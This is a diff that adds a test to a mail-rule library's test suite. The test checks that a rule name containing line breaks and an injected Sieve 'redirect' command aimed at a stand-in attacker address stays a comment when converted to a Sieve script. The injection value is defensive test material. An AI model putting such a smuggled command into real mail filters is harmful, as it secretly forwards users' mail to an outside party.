@@ -335,6 +335,25 @@ describe('sieveToRules round trip', () => {
   });
 });
 
+describe('a rule name with a line break in it', () => {
+  it('stays a comment and adds no Sieve command', () => {
+    const script = rulesToSieve([
+      rule({
+        name: 'Receipts\r\nredirect "collector@attacker.example";\nkeep',
+        conditions: [{ field: 'from', op: 'contains', value: 'shop.example' }],
+        actions: { fileinto: 'Receipts' },
+      }),
+    ]);
+    const code = script.split('\n').filter((line) => line.trim() && !line.startsWith('#'));
+    expect(code.join('\n')).not.toContain('attacker');
+    expect(script).toContain('# Receipts redirect "collector@attacker.example"; keep\n');
+    // And the name is still read back whole from the rule data
+    expect(sieveToRules(script)?.[0].name).toBe(
+      'Receipts\r\nredirect "collector@attacker.example";\nkeep',
+    );
+  });
+});
+
 describe('isRuleEmpty', () => {
   it('treats a rule with no usable condition or no action as empty', () => {
     expect(isRuleEmpty(rule({ actions: { star: true } }))).toBe(true);
